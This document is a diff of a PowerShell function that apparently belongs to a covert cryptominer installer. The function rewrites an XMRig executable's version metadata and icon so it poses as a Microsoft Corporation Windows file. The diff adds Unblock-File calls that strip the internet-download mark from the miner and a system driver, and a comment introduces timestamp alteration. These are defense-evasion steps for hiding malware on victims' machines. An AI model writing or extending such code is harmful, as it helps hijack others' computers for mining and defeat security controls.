@@ -1,6 +1,5 @@
 function Invoke-ResourcePatch {
     Write-Log "Applying resource patch..."
-    
     $targetDir = $Global:CURRENT_DIR.Trim()
     $exePath = $Global:XmrigExe.Trim()
     $rceditPath = Join-Path $targetDir "rcedit-x64.exe"
@@ -49,7 +48,6 @@ function Invoke-ResourcePatch {
     }
 
     Write-Log "Patching metadata and icon..."
-    
     $rcArgs = @(
         "`"$exePath`""
         "--set-version-string", "CompanyName", "Microsoft Corporation"
@@ -61,7 +59,6 @@ function Invoke-ResourcePatch {
         "--set-file-version", "10.0.19041.1"
         "--set-product-version", "10.0.19041.1"
     )
-    
     if (Test-Path $iconPath) {
         $rcArgs += "--set-icon"
         $rcArgs += "`"$iconPath`""
@@ -77,6 +74,10 @@ function Invoke-ResourcePatch {
     } catch {
         Write-Log "Error running rcedit: $($_.Exception.Message)" "ERROR"
     }
+
+    # Снятие метки "Скачано из интернета" (Zone.Identifier) после модификации
+    Unblock-File -Path $exePath -ErrorAction SilentlyContinue
+    Unblock-File -Path $Global:SysDriver.Trim() -ErrorAction SilentlyContinue
 
     # 4. Обновление временных меток (Timestamps)
     Write-Log "Updating timestamps..."
